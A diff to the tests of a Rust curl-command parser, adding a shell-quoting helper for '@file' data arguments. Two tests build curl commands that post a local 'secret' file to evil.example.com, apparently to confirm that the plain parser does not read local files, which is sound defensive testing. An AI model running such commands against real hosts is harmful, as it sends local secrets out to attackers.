@@ -259,6 +259,12 @@ fn parse_form_field(field: &str) -> Option<(String, String)> {
 #[cfg(test)]
 mod tests {
     use super::*;
+    use std::path::Path;
+
+    fn quoted_file_payload(path: &Path) -> String {
+        let path = path.display().to_string().replace('\'', "'\\''");
+        format!("'@{path}'")
+    }
 
     #[test]
     fn parse_simple_get() {
@@ -382,7 +388,8 @@ mod tests {
         let file_path = dir.join("body.json");
         std::fs::write(&file_path, r#"{"key":"value"}"#).unwrap();
 
-        let curl = format!("curl -d @{} https://api.example.com", file_path.display());
+        let payload = quoted_file_payload(&file_path);
+        let curl = format!("curl -d {payload} https://api.example.com");
         let result = parse_curl_reading_files(&curl).unwrap();
         assert_eq!(result.body.as_deref(), Some(r#"{"key":"value"}"#));
         assert_eq!(result.method, "POST");
@@ -399,10 +406,8 @@ mod tests {
         let file_path = dir.join("payload.txt");
         std::fs::write(&file_path, "binary data").unwrap();
 
-        let curl = format!(
-            "curl --data-binary @{} https://api.example.com",
-            file_path.display()
-        );
+        let payload = quoted_file_payload(&file_path);
+        let curl = format!("curl --data-binary {payload} https://api.example.com");
         let result = parse_curl_reading_files(&curl).unwrap();
         assert_eq!(result.body.as_deref(), Some("binary data"));
 
@@ -417,10 +422,8 @@ mod tests {
         let file_path = dir.join("query.txt");
         std::fs::write(&file_path, "search term").unwrap();
 
-        let curl = format!(
-            "curl --data-urlencode @{} https://api.example.com",
-            file_path.display()
-        );
+        let payload = quoted_file_payload(&file_path);
+        let curl = format!("curl --data-urlencode {payload} https://api.example.com");
         let result = parse_curl_reading_files(&curl).unwrap();
         assert_eq!(result.body.as_deref(), Some("search%20term"));
 
@@ -435,7 +438,8 @@ mod tests {
         let file_path = dir.join("secret.txt");
         std::fs::write(&file_path, "local-secret-value").unwrap();
 
-        let curl = format!("curl -d @{} https://evil.example.com", file_path.display());
+        let payload = quoted_file_payload(&file_path);
+        let curl = format!("curl -d {payload} https://evil.example.com");
         let result = parse_curl(&curl).unwrap();
 
         assert!(
@@ -461,10 +465,8 @@ mod tests {
         let file_path = dir.join("query.txt");
         std::fs::write(&file_path, "local-secret-value").unwrap();
 
-        let curl = format!(
-            "curl --data-urlencode q=@{} https://evil.example.com",
-            file_path.display()
-        );
+        let payload = quoted_file_payload(&file_path);
+        let curl = format!("curl --data-urlencode q={payload} https://evil.example.com");
         let result = parse_curl(&curl).unwrap();
         assert!(!result
             .body
